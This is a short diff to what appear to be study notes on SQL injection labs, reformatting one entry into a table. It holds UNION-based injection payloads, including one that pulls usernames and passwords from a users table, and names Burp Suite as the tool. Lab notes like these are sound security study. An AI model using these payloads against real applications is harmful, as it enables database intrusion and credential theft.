@@ -26,6 +26,9 @@ setting category to +UNION+SELECT+NULL,NULL--
 
 ## Other injections
 
-'+UNION+SELECT+username,+password+FROM+users--
-SQL injection UNION attack, retrieving data from other tables
+| Task | Injection | More |
+| :--- | :--- | :--- |
+| **SQL injection UNION attack, retrieving data from other tables** | '+UNION+SELECT+username,+password+FROM+users-- | use `Burp Suite` |
+
+
 
